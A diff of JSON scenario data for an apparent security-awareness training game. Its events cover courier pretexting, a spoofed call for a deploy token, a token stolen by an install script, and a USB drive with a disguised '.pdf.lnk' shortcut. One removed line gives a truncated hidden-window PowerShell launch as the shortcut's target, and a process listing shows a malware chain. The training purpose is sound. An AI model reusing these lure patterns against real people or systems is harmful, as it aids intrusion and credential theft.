-                "label": "Block this sender",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Pay it in the Fleet app; tell the desk.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Report the text and block the toll agency.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-courier-server-room",
-      "slot": "E",
-      "record": {
-        "id": "universal-courier-server-room",
-        "isAttack": true,
-        "difficulty": "medium",
-        "title": "The part for the server closet",
-        "debrief": "Tell: no ticket and no booked delivery behind a confident courier. Lever: helpfulness. Habit: deliveries stop at reception; check the visitor log and call IT on the directory number, not the slip. Real case: in 2026 the FBI warned that Silent Ransom Group sent people into offices to steal data.",
-        "family": "physical_pretext",
-        "familyLabel": "Physical access pretexts",
-        "setting": "{{now.weekday}}, 11:00. You are near the glass door to the lift landing.",
-        "message": "A courier at the glass door has a delivery for IT.",
-        "beats": [
-          {
-            "when": "11:00",
-            "host": "lobbyDoor",
-            "medium": "DOOR_VISITOR",
-            "trigger": "Door",
-            "notification": "Someone is at the glass door to the lift landing",
-            "artifact": {
-              "from": "",
-              "replyTo": "",
-              "subject": "Delivery for IT",
-              "body": "A courier holds up a box and a delivery slip.",
-              "finePrint": "",
-              "attachment": "Delivery slip",
-              "senderPhoneOrHandle": "555-0172",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Marco Vela",
-              "jobTitle": "Courier, Birchstone Logistics",
-              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "slip",
-                "label": "Delivery slip",
-                "value": "Birchstone Logistics · INC-48213 · Deliver to: server room · Contact 555-0172"
-              },
-              {
-                "key": "verify.1",
-                "label": "Visitor log",
-                "value": "No courier or IT delivery booked today."
-              },
-              {
-                "key": "verify.2",
-                "label": "IT ticket page",
-                "value": "No ticket INC-48213."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "slip",
-                "find": "server room",
-                "note": "Deliveries go to reception, never past the door."
-              },
-              {
-                "field": "slip",
-                "find": "INC-48213",
-                "note": "Check the number on the IT ticket page."
-              }
-            ],
-            "records": [
-              {
-                "app": "browser",
-                "table": "bookmarks",
-                "id": "it-tickets",
-                "title": "IT tickets",
-                "status": "Company",
-                "fields": [
-                  {
-                    "key": "url",
-                    "value": "https://support.{{org.domain}}/"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              },
-              {
-                "name": "Reception",
-                "number": "555-0110"
-              }
-            ],
-            "dialogue": {
-              "start": "d1",
-              "nodes": [
-                {
-                  "id": "d1",
-                  "speaker": "Marco",
-                  "text": "Hi! Delivery for IT, a replacement network part. Ticket INC-48213. They said drop it in the server room.",
-                  "replies": [
-                    {
-                      "text": "Let's take it down to reception.",
-                      "action": "walk"
-                    },
-                    {
-                      "text": "Which ticket was that again?",
-                      "next": "d2"
-                    },
-                    {
-                      "text": "Sure, come through. It's on the left.",
-                      "action": "hold"
-                    }
-                  ]
-                },
-                {
-                  "id": "d2",
-                  "speaker": "Marco",
-                  "text": "INC-48213. I've got two more drops, so if you could badge me in, I'll be two minutes.",
-                  "replies": [
-                    {
-                      "text": "I'll ring the number on your slip.",
-                      "action": "dial-slip"
-                    },
-                    {
-                      "text": "OK, follow me.",
-                      "action": "hold"
-                    },
-                    {
-                      "text": "Let's go down to reception.",
-                      "action": "walk"
-                    }
-                  ]
-                }
-              ]
-            },
-            "verify": [],
-            "actions": [
-              {
-                "id": "hold",
-                "control": "world.door.hold",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Hold the door open",
-                "lines": [
-                  "Marco: Cheers! Server room's this way, yeah?"
-                ]
-              },
-              {
-                "id": "walk",
-                "control": "world.walk.reception",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Go to reception",
-                "lines": [
-                  "Marco: Fine, but I've got two more drops."
-                ]
-              },
-              {
-                "id": "shut",
-                "control": "world.door.close",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Shut the door",
-                "lines": []
-              },
-              {
-                "id": "dial-slip",
-                "control": "phone.dial",
-                "arg": "5550172",
-                "choiceKey": "c",
-                "label": "Call 555-0172",
-                "lines": [
-                  "Dispatch: Yep, that's our driver. Just let him up, thanks."
-                ]
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Hold the door and show the courier to the server closet.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Keep the door shut and walk them to reception.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Call the contact number on the delivery slip.",
-                "reaction": "Ringing…"
               }
             ]
           },
           {
-            "when": "+3m",
-            "host": "npc.approach",
-            "medium": "NPC_DIALOGUE",
-            "trigger": "Meeting",
-            "notification": "Marco catches up with you at reception",
-            "artifact": {
-              "from": "",
-              "replyTo": "",
-              "subject": "At reception",
-              "body": "Reception is busy with a visitor. Marco holds the box out to you.",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Marco Vela",
-              "jobTitle": "Courier, Birchstone Logistics",
-              "appearance": "Hi-vis vest, handheld scanner, a small box marked 'Network part – fragile'.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "verify.1",
-                "label": "Visitor log",
-                "value": "No courier or IT delivery booked today."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100",
-                "value": "No ticket INC-48213 and no part on order."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "body",
-                "find": "box",
-                "note": "No ticket, no booking, and still it must reach the server closet."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
-            "dialogue": {
-              "start": "r1",
-              "nodes": [
-                {
-                  "id": "r1",
-                  "speaker": "Marco",
-                  "text": "It has to be in the server room by twelve or their outage drags on. Can you sign and take it up?",
-                  "replies": [
-                    {
-                      "text": "Fine, I'll take it up myself.",
-                      "action": "carry"
-                    },
-                    {
-                      "text": "Reception will hold it for IT.",
-                      "action": "leave"
-                    },
-                    {
-                      "text": "I'll sign, and IT can collect it from me.",
-                      "action": "sign"
-                    }
-                  ]
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "We haven't ordered anything. Please keep the box at reception."
-              }
-            ],
-            "actions": [
-              {
-                "id": "leave",
-                "control": "world.parcel.leaveReception",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Leave at reception",
-                "lines": []
-              },
-              {
-                "id": "back",
-                "control": "world.walk.away",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Head back upstairs",
-                "lines": []
-              },
-              {
-                "id": "carry",
-                "control": "world.parcel.carryIt",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Carry it upstairs myself",
-                "lines": []
-              },
-              {
-                "id": "sign",
-                "control": "world.parcel.sign",
-                "arg": "",
-                "choiceKey": "c",
-                "label": "Sign and keep it for IT",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Leave it at reception and head back up.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Carry the parcel up to the server closet myself.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Sign for it and keep it at my desk for IT.",
-                "reaction": ""
-              }
-            ],
-            "condition": "beat1 == b"
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "software-engineer-devops-key-call",
-      "slot": "C",
-      "record": {
-        "id": "software-engineer-devops-key-call",
-        "isAttack": true,
-        "difficulty": "high",
-        "title": "The token for the release",
-        "debrief": "Tell: none on the call; caller ID was spoofed. Lever: helpfulness. Habit: never share a secret by voice; call back on the directory line and use a vault request. Real case: in 2023 an attacker cloned an IT employee's voice to talk a Retool employee into handing over an MFA code.",
-        "family": "secret_request",
-        "familyLabel": "Secret requests",
-        "setting": "{{now.weekday}}, 11:15. It's release day and you're the platform on-call.",
-        "message": "A DevOps colleague calls asking for the CI deploy token.",
-        "beats": [
-          {
-            "when": "11:15",
-            "host": "deskPhone",
-            "medium": "PHONE_CALL",
-            "trigger": "Phone",
-            "notification": "Incoming call: Dana Ortiz (DevOps)",
-            "artifact": {
-              "from": "Dana Ortiz (DevOps)",
-              "replyTo": "",
-              "subject": "",
-              "body": "",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "555-0137",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "Dana Ortiz",
-              "jobTitle": "DevOps engineer (as heard)",
-              "appearance": "Voice only. Calm, a bit hurried, release-day noise behind.",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "caller",
-                "label": "Caller ID",
-                "value": "Dana Ortiz (DevOps) · 555-0137"
-              },
-              {
-                "key": "verify.1",
-                "label": "Vault access requests",
-                "value": "No pending requests from Dana."
-              },
-              {
-                "key": "verify.2",
-                "label": "Dana's directory line, 555-0137 (you dial)",
-                "value": "Dana: I'm in a planning meeting and haven't called anyone."
-              }
-            ],
-            "inspect": [],
-            "records": [
-              {
-                "app": "work",
-                "table": "vault",
-                "id": "VAULT-ci-deploy",
-                "title": "Secret: ci-deploy token",
-                "status": "Active",
-                "fields": [
-                  {
-                    "key": "owner",
-                    "value": "Platform (your team)"
-                  },
-                  {
-                    "key": "approver today",
-                    "value": "You (release on-call)"
-                  }
-                ],
-                "actions": [
-                  {
-                    "key": "reveal",
-                    "value": "Reveal the secret"
-                  },
-                  {
-                    "key": "shareLink",
-                    "value": "Create one-time link"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Dana Ortiz (DevOps)",
-                "number": "555-0137"
-              }
-            ],
-            "dialogue": {
-              "start": "d1",
-              "nodes": [
-                {
-                  "id": "d1",
-                  "speaker": "Dana",
-                  "text": "Hey {{player.first_name}}, Dana from DevOps. The release pipeline's failing at deploy; the CI token rotated and my vault access is stuck. Can you pull ci-deploy for me?",
-                  "replies": [
-                    {
-                      "text": "What's failing exactly?",
-                      "next": "d2"
-                    },
-                    {
-                      "text": "I'll call you back on your line.",
-                      "action": "hangup"
-                    },
-                    {
-                      "text": "Can I send you a one-time link instead?",
-                      "action": "link"
-                    }
-                  ]
-                },
-                {
-                  "id": "d2",
-                  "speaker": "Dana",
-                  "text": "The rollback window closes at 11:30. Whatever's fastest, honestly.",
-                  "replies": [
-                    {
-                      "text": "I'll send a one-time link.",
-                      "action": "link"
-                    },
-                    {
-                      "text": "Reading it now.",
-                      "action": "reveal"
-                    },
-                    {
-                      "text": "Calling you straight back.",
-                      "next": "d3"
-                    }
-                  ]
-                },
-                {
-                  "id": "d3",
-                  "speaker": "Dana",
-                  "text": "OK, but quick. I'm on the bridge call.",
-                  "replies": [
-                    {
-                      "text": "Calling you back now.",
-                      "action": "hangup"
-                    },
-                    {
-                      "text": "Never mind, here it is.",
-                      "action": "reveal"
-                    }
-                  ]
-                },
-                {
-                  "id": "bye",
-                  "speaker": "Dana",
-                  "text": "Thanks.",
-                  "replies": []
-                }
-              ]
-            },
-            "verify": [
-              {
-                "who": "it",
-                "says": "Not Dana. Don't share it; we're watching the pipeline."
-              }
-            ],
-            "actions": [
-              {
-                "id": "reveal",
-                "control": "work.action",
-                "arg": "VAULT-ci-deploy.reveal",
-                "choiceKey": "a",
-                "label": "Reveal the secret",
-                "lines": []
-              },
-              {
-                "id": "link",
-                "control": "work.action",
-                "arg": "VAULT-ci-deploy.shareLink",
-                "choiceKey": "c",
-                "label": "Create one-time link",
-                "lines": []
-              },
-              {
-                "id": "hangup",
-                "control": "phone.hangup",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Hang up",
-                "lines": []
-              },
-              {
-                "id": "tell-sec",
-                "control": "chat.reply.send",
-                "arg": "thread:security",
-                "choiceKey": "b",
-                "label": "ci-deploy call",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Reveal the token in the vault and read it out.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Hang up and tell security in chat.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Send a one-time link instead of reading it out.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "universal-calendar-invite-lure-twin",
-      "slot": null,
-      "record": {
-        "id": "universal-calendar-invite-lure-twin",
-        "isAttack": false,
-        "difficulty": "medium",
-        "title": "The briefing in five minutes",
-        "debrief": "Real: a {{org.domain}} organizer, a meet.{{org.domain}} link, and the briefing in HR's calendar. Habit: check the organizer, then join, as you did.",
-        "family": "credential_phishing",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 11:30. You're between tasks.",
-        "message": "A confidential briefing about your team appears in your calendar.",
-        "beats": [
-          {
-            "when": "11:30",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "Invitation: Team changes briefing (confidential), 11:35",
-            "artifact": {
-              "from": "{{people.hr_partner.full_name}}",
-              "replyTo": "",
-              "subject": "Team changes briefing (confidential)",
-              "body": "Short briefing on changes to your team before the wider announcement. Please read the pack before we start.\n\n[Open briefing pack]   [Accept]   [Decline]",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "invite.start",
-                "label": "Start",
-                "value": "11:35"
-              },
-              {
-                "key": "invite.end",
-                "label": "End",
-                "value": "11:55"
-              },
-              {
-                "key": "invite.organizer",
-                "label": "Organizer",
-                "value": "{{people.hr_partner.email_local}}@{{org.domain}}"
-              },
-              {
-                "key": "invite.joinUrl",
-                "label": "Pack and join link",
-                "value": "https://meet.{{org.domain}}/team-briefing"
-              },
-              {
-                "key": "verify.1",
-                "label": "Your calendar and HR's",
-                "value": "11:35 · Team changes briefing, HR."
-              },
-              {
-                "key": "verify.2",
-                "label": "Chat with {{people.hr_partner.first_name}}",
-                "value": "{{people.hr_partner.first_name}}: Yes, join at 2, it's short."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "invite.organizer",
-                "find": "{{org.domain}}",
-                "note": "The company's own domain."
-              }
-            ],
-            "records": [],
-            "contacts": [],
-            "verify": [
-              {
-                "who": "it",
-                "says": "That's HR's invite. Join it."
-              }
-            ],
-            "actions": [
-              {
-                "id": "join",
-                "control": "calendar.join",
-                "arg": "",
-                "choiceKey": "a",
-                "label": "Join",
-                "lines": []
-              },
-              {
-                "id": "tell-hr",
-                "control": "chat.reply.send",
-                "arg": "thread:hr",
-                "choiceKey": "a",
-                "label": "Joining now",
-                "lines": []
-              },
-              {
-                "id": "report",
-                "control": "calendar.report",
-                "arg": "",
-                "choiceKey": "b",
-                "label": "Report to IT",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Join and tell HR you're on.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Report the invite to IT to be safe.",
-                "reaction": ""
-              }
-            ]
-          }
-        ]
-      }
-    },
-    {
-      "eventId": "software-engineer-admin-pc-alert",
-      "slot": "F",
-      "record": {
-        "id": "software-engineer-admin-pc-alert",
-        "isAttack": true,
-        "difficulty": "high",
-        "title": "The token you didn't make",
-        "debrief": "Tell: a token created from Node.js on your laptop at 10:02, by the take-home. Lever: urgency. Habit: revoke tokens you didn't create and tell security. Real case: CISA's 2025 npm alert: stolen developer tokens were used to publish poisoned packages.",
-        "family": "token_theft",
-        "familyLabel": "Token theft",
-        "setting": "{{now.weekday}}, 11:40. You're back from the release call.",
-        "message": "A notice pops up on your PC.",
-        "beats": [
-          {
-            "when": "11:40",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "CodeHost — A new personal access token was added",
-            "artifact": {
-              "from": "CodeHost",
-              "replyTo": "",
-              "subject": "A new personal access token was added",
-              "body": "A new personal access token was added to your account.\n\nTokens with workflow scope can push to protected branches. Unreviewed tokens stay active.\n\n[Review token]   [Keep]   [Revoke]",
-              "finePrint": "",
-              "attachment": "",
-              "senderPhoneOrHandle": "",
-              "senderBadge": "",
-              "transcript": []
-            },
-            "npc": {
-              "name": "",
-              "jobTitle": "",
-              "appearance": "",
-              "dialogue": [],
-              "participants": []
-            },
-            "supportingData": [
-              {
-                "key": "token.created",
-                "label": "Token details: created from",
-                "value": "Node.js on your laptop, 10:02 (take-home/scripts/prepare.js)"
-              },
-              {
-                "key": "verify.1",
-                "label": "Change calendar",
-                "value": "No changes scheduled for your account today."
-              },
-              {
-                "key": "verify.2",
-                "label": "Security on-call, 555-0105 (you dial)",
-                "value": "Security: That token was minted from your laptop by Node. Revoke it."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "token.created",
-                "find": "prepare.js",
-                "note": "Created by the take-home's install script, not by you."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "codehost",
-                "id": "token-ci-cache",
-                "title": "Token 'ci-cache' (repo, workflow)",
-                "status": "Active",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "keep",
-                    "value": "Keep token"
-                  },
-                  {
-                    "key": "revoke",
-                    "value": "Revoke token"
-                  },
-                  {
-                    "key": "revokeAll",
-                    "value": "Revoke all my tokens"
-                  },
-                  {
-                    "key": "changePassword",
-                    "value": "Change password"
-                  }
-                ]
-              }
-            ],
-            "contacts": [
-              {
-                "name": "Security on-call",
-                "number": "555-0105"
-              }
-            ],
-            "verify": [
-              {
-                "who": "it",
-                "says": "Not yours. Revoke it and leave the laptop on."
-              }
-            ],
-            "actions": [
-              {
-                "id": "keep",
-                "control": "work.action",
-                "arg": "token-ci-cache.keep",
-                "choiceKey": "a",
-                "label": "Keep token",
-                "lines": []
-              },
-              {
-                "id": "password",
-                "control": "work.action",
-                "arg": "token-ci-cache.changePassword",
-                "choiceKey": "b",
-                "label": "Change password",
-                "lines": []
-              },
-              {
-                "id": "revoke",
-                "control": "work.action",
-                "arg": "token-ci-cache.revoke",
-                "choiceKey": "c",
-                "label": "Revoke token",
-                "lines": []
-              },
-              {
-                "id": "tell-sec",
-                "control": "chat.reply.send",
-                "arg": "thread:security",
-                "choiceKey": "c",
-                "label": "Not my token",
-                "lines": []
-              }
-            ],
-            "choices": [
-              {
-                "key": "a",
-                "text": "Keep it; it's probably from a tool I set up.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Change my password and carry on.",
-                "reaction": ""
-              },
-              {
-                "key": "c",
-                "text": "Revoke the token and tell security in chat.",
-                "reaction": ""
-              }
-            ],
-            "condition": "l1.A4 == a"
-          },
-          {
-            "when": "11:40",
+            "when": "09:35",
             "host": "pc.files",
             "medium": "PC_FILES",
             "trigger": "Computer",
-            "notification": "{{org.name}} Endpoint Protection — 1 item from drive E: was quarantined",
+            "notification": "USB drive (E:) · HR_PAYROLL_Q4",
+            "condition": "beat1 == a",
             "artifact": {
               "from": "",
               "replyTo": "",
-              "subject": "Drive E: (Salary review)",
-              "body": "The drive you plugged in earlier is still connected. A new file has appeared next to the salary sheet.",
+              "subject": "Drive E: (HR_PAYROLL_Q4)",
+              "body": "Drive from unknown manufacturer · Volume label: HR_PAYROLL_Q4 · Last modified: Today 6:14 AM",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -2537,134 +1196,245 @@
               "dialogue": [],
               "participants": []
             },
-            "supportingData": [
-              {
-                "key": "file.type",
-                "label": "Type",
-                "value": "Shortcut (.lnk), 2 KB"
-              },
-              {
-                "key": "file.target",
-                "label": "Target",
-                "value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden …"
-              },
-              {
-                "key": "verify.1",
-                "label": "{{org.name}} protection history",
-                "value": "Quarantined: update.vbs from E:, 10:31. One process still active."
-              },
-              {
-                "key": "verify.2",
-                "label": "Service desk, 555-0100 (you dial)",
-                "value": "We see your PC calling out since 10:31. Leave it on; we're isolating it."
-              }
-            ],
-            "inspect": [
-              {
-                "field": "file.type",
-                "find": "Shortcut",
-                "note": "Not a PDF: a shortcut that runs a program."
-              }
-            ],
-            "records": [],
-            "contacts": [
-              {
-                "name": "Service Desk",
-                "number": "555-0100"
-              }
-            ],
             "files": [
               {
-                "name": "Salary review.xlsx",
-                "size": "18 KB",
+                "name": "Salary Review 2025 - final.xlsx",
+                "size": "4.2 MB",
                 "folder": "E:/",
                 "kind": "file"
               },
               {
-                "name": "Salary review (safe copy).pdf.lnk",
-                "size": "2 KB",
+                "name": "Teams meeting notes - Q4 planning.docx",
+                "size": "1.7 MB",
+                "folder": "E:/",
+                "kind": "file"
+              },
+              {
+                "name": "HR contact list.pdf.lnk",
+                "size": "8 KB",
                 "folder": "E:/",
                 "kind": "shortcut"
+              },
+              {
+                "name": "README - payroll export.txt",
+                "size": "3 KB",
+                "folder": "E:/",
+                "kind": "file"
               }
             ],
-            "verify": [],
+            "supportingData": [
+              {
+                "key": "file.drive",
+                "label": "Drive",
+                "value": "Drive from unknown manufacturer · Volume label: HR_PAYROLL_Q4 · Last modified: Today 6:14 AM"
+              }
+            ],
+            "inspect": [
+              {
+                "field": "file.drive"
+              }
+            ],
             "actions": [
               {
-                "id": "eject",
+                "id": "files-open-0",
+                "control": "files.open",
+                "arg": "Salary Review 2025 - final.xlsx",
+                "choiceKey": "a",
+                "label": "Open Salary Review 2025 - final.xlsx",
+                "lines": []
+              },
+              {
+                "id": "files-open-1",
+                "control": "files.open",
+                "arg": "Teams meeting notes - Q4 planning.docx",
+                "choiceKey": "a",
+                "label": "Open Teams meeting notes - Q4 planning.docx",
+                "lines": []
+              },
+              {
+                "id": "files-open-2",
+                "control": "files.open",
+                "arg": "HR contact list.pdf.lnk",
+                "choiceKey": "a",
+                "label": "Open HR contact list.pdf.lnk",
+                "lines": []
+              },
+              {
+                "id": "files-open-3",
+                "control": "files.open",
+                "arg": "README - payroll export.txt",
+                "choiceKey": "c",
+                "label": "Open README - payroll export.txt",
+                "lines": []
+              },
+              {
+                "id": "files-eject-4",
                 "control": "files.eject",
                 "arg": "",
-                "choiceKey": "a",
-                "label": "Eject drive",
-                "lines": []
-              },
-              {
-                "id": "report-file",
-                "control": "files.report",
-                "arg": "Salary review (safe copy).pdf.lnk",
-                "choiceKey": "a",
-                "label": "Report file",
-                "lines": []
-              },
-              {
-                "id": "open",
-                "control": "files.open",
-                "arg": "Salary review (safe copy).pdf.lnk",
                 "choiceKey": "b",
-                "label": "Open safe copy",
+                "label": "⏏ Eject Drive Without Opening",
                 "lines": []
               },
               {
-                "id": "delete",
-                "control": "files.delete",
-                "arg": "Salary review (safe copy).pdf.lnk",
-                "choiceKey": "c",
-                "label": "Delete file",
+                "id": "files-report-5",
+                "control": "files.report",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "📋 Report to IT",
                 "lines": []
               }
             ],
             "choices": [
               {
                 "key": "a",
-                "text": "Eject the drive and report the file.",
-                "reaction": ""
-              },
-              {
-                "key": "b",
-                "text": "Open the 'safe copy' to see the salary file.",
+                "text": "Open Salary Review 2025 - final.xlsx / Open Teams meeting notes - Q4 planning.docx / Open HR contact list.pdf.lnk",
                 "reaction": ""
               },
               {
                 "key": "c",
-                "text": "Delete the new file and carry on.",
+                "text": "Open README - payroll export.txt",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "⏏ Eject Drive Without Opening / 📋 Report to IT",
                 "reaction": ""
               }
-            ],
-            "condition": "l1.D == a && l1.A4 != a"
+            ]
           }
-        ]
-      },
-      "otherwise": {
-        "id": "software-engineer-admin-pc-alert-twin",
-        "isAttack": false,
-        "difficulty": "high",
-        "title": "The token you didn't make",
-        "debrief": "Real: platform automation created it under CHG-1215. Habit: check where it came from, then keep it, as you did.",
-        "family": "token_theft",
-        "familyLabel": "Legitimate look-alike",
-        "setting": "{{now.weekday}}, 11:40. You're back from the release call.",
-        "message": "A notice pops up on your PC.",
+        ],
+        "gradeAllBeats": true
+      }
+    },
+    {
+      "eventId": "l1main-courier-door",
+      "slot": "E",
+      "record": {
+        "id": "l1main-courier-door",
+        "isAttack": true,
+        "difficulty": "medium",
+        "title": "Courier at the door",
+        "family": "physical_pretext",
+        "familyLabel": "Physical access pretexts",
+        "debrief": "An unverified visitor asking for the server room is the attack. The DHL uniform was purchased online for £40. The 'compatibility check' was cover for installing a network tap. Legitimate couriers deliver to reception; they never need access to server rooms or network equipment. Always verify with reception/security before allowing access to sensitive areas.",
+        "setting": "Unexpected delivery. The courier has an unusual request after you sign. What do you do?",
+        "message": "Unexpected delivery. The courier has an unusual request after you sign. What do you do?",
         "beats": [
           {
-            "when": "11:40",
-            "host": "pc.mail",
-            "medium": "PC_EMAIL",
-            "trigger": "Computer",
-            "notification": "CodeHost — A new personal access token was added",
+            "when": "09:41",
+            "host": "lobbyDoor",
+            "medium": "DOOR_VISITOR",
+            "trigger": "Door",
+            "notification": "Delivery for this address",
             "artifact": {
-              "from": "CodeHost",
+              "from": "",
               "replyTo": "",
-              "subject": "A new personal access token was added",
-              "body": "A new personal access token was added to your account.\n\nTokens with workflow scope can push to protected branches. Unreviewed tokens stay active.\n\n[Review token]   [Keep]   [Revoke]",
+              "subject": "Delivery for this address",
+              "body": "DHL Express Delivery · Server Components — Handle with care",
+              "finePrint": "",
+              "attachment": "",
+              "senderPhoneOrHandle": "",
+              "senderBadge": "",
+              "transcript": []
+            },
+            "npc": {
+              "name": "Courier",
+              "jobTitle": "DHL Express",
+              "appearance": "",
+              "dialogue": [],
+              "participants": []
+            },
+            "dialogue": {
+              "start": "c1",
+              "nodes": [
+                {
+                  "id": "c1",
+                  "speaker": "Courier",
+                  "text": "DHL Express, delivery for the office. I have a package for your IT department.",
+                  "replies": [
+                    {
+                      "text": "Sign for Delivery",
+                      "next": "c2"
+                    }
+                  ]
+                },
+                {
+                  "id": "c2",
+                  "speaker": "Courier",
+                  "text": "Thanks. Also — I need to quickly check a few network ports in your server room to confirm this hardware will be compatible. Only takes 2 minutes.",
+                  "replies": [
+                    {
+                      "text": "Sure, come in →",
+                      "action": "world-door-hold-0"
+                    },
+                    {
+                      "text": "Wait here, I'll get security",
+                      "action": "world-walk-reception-1"
+                    }
+                  ]
+                }
+              ]
+            },
+            "actions": [
+              {
+                "id": "world-door-hold-0",
+                "control": "world.door.hold",
+                "arg": "",
+                "choiceKey": "a",
+                "label": "Sure, come in →",
+                "lines": []
+              },
+              {
+                "id": "world-walk-reception-1",
+                "control": "world.walk.reception",
+                "arg": "",
+                "choiceKey": "b",
+                "label": "Wait here, I'll get security",
+                "lines": []
+              }
+            ],
+            "choices": [
+              {
+                "key": "a",
+                "text": "Sure, come in →",
+                "reaction": ""
+              },
+              {
+                "key": "b",
+                "text": "Wait here, I'll get security",
+                "reaction": ""
+              }
+            ]
+          }
+        ],
+        "gradeAllBeats": false
+      }
+    },
+    {
+      "eventId": "l1main-admin-process",
+      "slot": "F",
+      "record": {
+        "id": "l1main-admin-process",
+        "isAttack": true,
+        "difficulty": "high",
+        "title": "Unknown process on the admin PC",
+        "family": "malware_incident",
+        "familyLabel": "Malware incident",
+        "debrief": "Ignoring it lets malware run: within minutes it exfiltrates contacts, installs a keylogger and joins a botnet. Killing processes doesn't remove malware; it restarts on the next reboot via registry persistence. Isolate the machine from the network AND involve the IT/security team immediately.",
+        "setting": "Back at your workstation, Task Manager shows svch0st.exe — with a zero — running from a temp folder under wscript.exe. It started 4 minutes ago. You remember the USB from earlier.",
+        "message": "An unknown process is running on your PC. The USB from earlier may have been a trap.",
+        "beats": [
+          {
+            "when": "09:47",
+            "host": "pc.popup",
+            "medium": "PC_POPUP",
+            "trigger": "Computer",
+            "notification": "SYSTEM ANOMALY · Task Manager",
+            "artifact": {
+              "from": "Task Manager",
+              "replyTo": "",
+              "subject": "Task Manager",
+              "body": "chrome.exe · PID 1842 · 1.2% · 180 MB · parent explorer.exe\nexplorer.exe · PID 1024 · 0.8% · 64 MB · parent winlogon.exe\nsvchost.exe · PID 892 · 1.4% · 48 MB · parent services.exe\nOneDrive.exe · PID 3120 · 0.3% · 96 MB · parent explorer.exe\nwscript.exe · PID 7481 · 9% · 42 MB · parent explorer.exe · E:\\HR contact list.pdf.lnk\nsvch0st.exe · PID 7502 · 34% · 128 MB · parent wscript.exe · C:\\Users\\Public\\AppData\\Temp\nrundll32.exe · PID 7519 · 8% · 32 MB · parent svch0st.exe · C:\\Users\\Public\\AppData\\Temp",
               "finePrint": "",
               "attachment": "",
               "senderPhoneOrHandle": "",
@@ -2680,122 +1450,83 @@
             },
             "supportingData": [
               {
-                "key": "token.created",
-                "label": "Token details: created from",
-                "value": "Platform automation (CHG-1215), 08:30"
-              },
-              {
-                "key": "verify.1",
-                "label": "Change calendar",
-                "value": "CHG-1215: CI cache tokens for engineers, {{now.weekday}} 08:30."
-              },
-              {
-                "key": "verify.2",
-                "label": "Security on-call, 555-0105 (you dial)",
-                "value": "Security: That's CHG-1215. Keep it."
+                "key": "popup.process",
+                "label": "svch0st.exe",
+                "value": "C:\\Users\\Public\\AppData\\Temp · parent wscript.exe · 34% CPU"
               }
             ],
             "inspect": [
               {
-                "field": "token.created",
-                "find": "CHG-1215",
-                "note": "Created under a change you can look up."
-              }
-            ],
-            "records": [
-              {
-                "app": "work",
-                "table": "codehost",
-                "id": "token-ci-cache",
-                "title": "Token 'ci-cache' (repo, workflow)",
-                "status": "Active",
-                "fields": [],
-                "actions": [
-                  {
-                    "key": "keep",
